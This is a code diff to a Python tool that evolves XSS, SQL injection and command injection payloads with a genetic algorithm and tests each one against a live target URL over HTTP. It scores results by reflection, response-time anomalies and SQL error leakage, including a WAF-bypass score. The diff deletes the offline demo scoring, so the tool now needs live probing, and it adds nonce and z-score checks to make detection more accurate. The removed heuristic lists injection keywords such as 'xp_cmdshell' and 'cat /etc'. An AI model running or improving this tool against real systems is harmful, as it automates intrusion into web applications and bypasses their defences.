@@ -14,6 +14,8 @@ import random
 import copy
 import time
 import hashlib
+import uuid
+import requests
 from dataclasses import dataclass, field
 from typing import List, Dict, Any, Callable, Tuple, Optional
 from enum import Enum
@@ -235,7 +237,9 @@ class GeneticPayloadBreeder:
         self.mutation_rate = mutation_rate
         self.crossover_rate = crossover_rate
         self.elite_count = max(1, int(population_size * elite_ratio))
-        self.fitness_fn = fitness_fn or self._default_fitness
+        self.fitness_fn = fitness_fn
+        if fitness_fn is None:
+            raise ValueError("LiveFitnessProbe required for accurate results - no more heuristic scoring!")
         self.gene_pool = gene_pool or list(PayloadGene)
         self.max_payload_length = max_payload_length
         self.min_payload_length = min_payload_length
@@ -274,47 +278,8 @@ class GeneticPayloadBreeder:
         chunk_size = max(2, len(payload) // 8)
         return [payload[i:i+chunk_size] for i in range(0, len(payload), chunk_size)]
 
-    # ── Default fitness (offline demo) ────────────────────
-    def _default_fitness(self, payload: str) -> FitnessScore:
-        """
-        Dummy fitness function for offline testing.
-        Replace with LiveFitnessProbe for production use.
-        """
-        score = FitnessScore()
-        
-        # Heuristic: longer payloads with diverse genes score higher
-        unique_chars = len(set(payload))
-        score.reflection_quality = min(1.0, unique_chars / 50.0)
-        
-        # XSS detection heuristics
-        xss_indicators = ["alert", "prompt", "confirm", "onerror", "onload", 
-                         "<script", "<img", "<svg", "javascript:"]
-        for indicator in xss_indicators:
-            if indicator.lower() in payload.lower():
-                score.xss_executed += 0.1
-        score.xss_executed = min(1.0, score.xss_executed)
-        
-        # SQLi detection heuristics
-        sqli_indicators = ["UNION", "SELECT", "OR 1=1", "AND SLEEP", "BENCHMARK",
-                          "WAITFOR", "--", "#", "xp_cmdshell", "information_schema"]
-        for indicator in sqli_indicators:
-            if indicator.upper() in payload.upper() or indicator.lower() in payload.lower():
-                score.sql_error_leaked += 0.1
-        score.sql_error_leaked = min(1.0, score.sql_error_leaked)
-        
-        # Command injection heuristics
-        cmd_indicators = ["cat /etc", "whoami", "id ", "uname", "ls -", "|", 
-                         "$( ", "`", "&&", ";"]
-        for indicator in cmd_indicators:
-            if indicator in payload:
-                score.cmd_executed += 0.1
-        score.cmd_executed = min(1.0, score.cmd_executed)
-        
-        # Diversity bonus
-        gene_diversity = len(set(payload.split())) / max(1, len(payload.split()))
-        score.waf_bypass_score = gene_diversity * 0.5
-        
-        return score
+    # ── Default fitness REMOVED - NO MORE HEURISTIC SCORING ────────────────────
+    # _default_fitness method DELETED - must use LiveFitnessProbe for real HTTP verification
 
     # ── Selection: tournament ─────────────────────────────
     def _tournament_select(self, fitnesses: List[FitnessScore], k: int = 3) -> int:
@@ -535,8 +500,7 @@ class LiveFitnessProbe:
         url: str, 
         param: str, 
         method: str = "GET",
-        baseline_time: float = 0.0,
-        baseline_length: int = 0,
+        baseline_mgr=None,  # NEW: BaselineManager from base_attack
         headers: Optional[Dict[str, str]] = None,
         cookies: Optional[Dict[str, str]] = None,
         timeout: int = 10,
@@ -545,13 +509,15 @@ class LiveFitnessProbe:
         self.url = url
         self.param = param
         self.method = method.upper()
-        self.baseline_time = baseline_time
-        self.baseline_length = baseline_length
+        self.baseline_mgr = baseline_mgr  # NEW
         self.headers = headers or {}
         self.cookies = cookies or {}
         self.timeout = timeout
         self.verify_ssl = verify_ssl
         self._request_count = 0
+        self._baseline_established = False
+        self._current_nonce = None
+        self._baseline_times = []  # For z-score calculation
 
     def _establish_baseline(self) -> Tuple[float, int]:
         """Establish baseline response time and length."""
@@ -580,10 +546,49 @@ class LiveFitnessProbe:
         except Exception:
             return 1.0, 5000  # Default baseline
 
+
+    def _inject_nonce(self, payload: str) -> str:
+        """Inject unique nonce into payload for verification."""
+        nonce = uuid.uuid4().hex[:8]
+        self._current_nonce = nonce
+        # Wrap nonce in a way that doesn't break the payload
+        if "<script>" in payload:
+            return payload.replace("<script>", f"<script>/*{nonce}*/")
+        if "UNION SELECT" in payload:
+            return f"{payload} /*{nonce}*/"
+        return f"{payload}{nonce}"
+
+    def _check_zscore_anomaly(self, response_time: float) -> bool:
+        """Check if response time is statistical outlier using z-score."""
+        if len(self._baseline_times) < 3:
+            return response_time > 4.0  # Fallback to absolute threshold
+        
+        import statistics
+        mean = statistics.mean(self._baseline_times)
+        stdev = statistics.stdev(self._baseline_times) if len(self._baseline_times) > 1 else 0
+        
+        if stdev == 0:
+            return response_time > mean * 1.2
+        
+        zscore = (response_time - mean) / stdev
+        return zscore > 3.0  # 3 standard deviations = outlier
+
+    async def _ensure_baseline(self):
+        """Establish baseline if not already done."""
+        if not self._baseline_established and self.baseline_mgr:
+            # Record baseline via BaselineManager
+            baseline = await self.baseline_mgr.record_baseline(None, self.url)
+            if baseline:
+                self._baseline_times = [baseline.get("time", 1.0)] * 5
+            self._baseline_established = True
+    
     def evaluate(self, payload: str) -> FitnessScore:
         """Send payload to target and compute multi-objective fitness."""
         score = FitnessScore()
         self._request_count += 1
+        
+        # Inject nonce for verification
+        payload_with_nonce = self._inject_nonce(payload)
         
         try:
             start = time.monotonic()
@@ -591,7 +596,7 @@ class LiveFitnessProbe:
             if self.method == "GET":
                 resp = requests.get(
                     self.url,
-                    params={self.param: payload},
+                    params={self.param: payload_with_nonce},
                     headers=self.headers,
                     cookies=self.cookies,
                     timeout=self.timeout,
@@ -620,19 +625,22 @@ class LiveFitnessProbe:
             elif resp.status_code == 200:
                 score.status_200_success = 0.3  # Potential bypass
             
-            # === Reflection quality ===
-            if payload.lower() in resp_lower:
-                score.reflection_quality = 0.7
-            elif any(chunk in resp_lower for chunk in payload.lower().split() if len(chunk) > 3):
+            # === Reflection quality (NONCE-BASED - NO FALSE POSITIVES) ===
+            nonce = self._current_nonce
+            if nonce and nonce in resp_lower:
+                # Nonce reflected = our request came back = TRUE POSITIVE
+                score.reflection_quality = 0.9
+            elif payload.lower() in resp_lower:
+                # Payload without nonce = lower confidence (might be cached)
                 score.reflection_quality = 0.3
             
-            # === Time anomaly (blind SQLi/CMDi signal) ===
-            if self.baseline_time > 0:
-                ratio = elapsed / self.baseline_time
-                if ratio > 5.0:
-                    score.time_anomaly = min(1.0, (ratio - 3) / 7)
-                elif ratio > 2.0:
-                    score.time_anomaly = 0.4
+            # === Time anomaly (Z-SCORE based - ADAPTIVE THRESHOLDS) ===
+            self._baseline_times.append(elapsed)
+            if len(self._baseline_times) > 10:
+                self._baseline_times.pop(0)
+            
+            if self._check_zscore_anomaly(elapsed):
+                score.time_anomaly = 0.9  # Statistical outlier = strong signal
             
             # === SQL error leakage ===
             for pattern in self.SQL_ERROR_PATTERNS:
